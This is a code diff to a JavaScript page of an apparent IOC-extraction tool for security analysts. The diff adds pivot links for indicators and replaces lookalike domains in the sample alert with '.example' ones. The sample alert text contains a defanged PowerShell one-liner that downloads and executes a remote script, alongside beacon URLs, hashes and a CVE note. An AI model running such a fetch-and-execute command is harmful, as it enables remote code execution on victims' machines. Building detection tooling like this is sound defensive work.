@@ -1,13 +1,13 @@
 import { defangIndicator, describeIps, extractIocs } from "../lib/ioc.js";
-import { $, copyButton, copyText, download, empty, h, live, pill } from "../ui.js";
+import { $, copyButton, copyText, download, empty, h, live, pill, pivotLinks } from "../ui.js";
 
 const LABELS = { url: "URLs", domain: "Domains", ipv4: "IPv4 addresses", ipv6: "IPv6 addresses", email: "Email addresses", sha256: "SHA-256", sha1: "SHA-1", md5: "MD5", cve: "CVEs" };
 const DEFANGABLE = new Set(["url", "domain", "ipv4", "email"]); // IPv6 has no common defang form
 const SAMPLE = `[ALERT] Suspicious outbound connection - WKS-FIN-07
 powershell.exe -nop -w hidden -c "IEX (New-Object Net.WebClient).DownloadString('hxxp://203.0.113[.]66/stage.ps1')"
-Beacon: hxxps://cdn-msft-update[.]com/api/v2/check?id=88f1 every 60s
+Beacon: hxxps://cdn-update-check[.]example/api/v2/check?id=88f1 every 60s
 Dropped C:\\Users\\Public\\invoice.pdf.exe  SHA256 9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08
-MD5 5d41402abc4b2a76b9719d911017c592 / internal relay 10.20.3.15 / reply-to billing@paypa1-support[.]com
+MD5 5d41402abc4b2a76b9719d911017c592 / internal relay 10.20.3.15 / reply-to billing@acmebank-support[.]example
 Exploited CVE-2024-3400 on the edge firewall.`;
 
 const input = $("#input");
@@ -37,7 +37,7 @@ function render() {
           "ul.ioc-list",
           {},
           list.map((v) =>
-            h("li", {}, h("span", {}, show(type, v)), type === "ipv4" ? pill(ipInfo[v].kind === "public" ? "medium" : "neutral", ipInfo[v].kind) : null),
+            h("li", {}, h("span", {}, show(type, v)), type === "ipv4" ? pill(ipInfo[v].kind === "public" ? "medium" : "neutral", ipInfo[v].kind) : null, type === "ipv4" && ipInfo[v].kind !== "public" ? null : pivotLinks(v, type)),
           ),
         ),
       ),
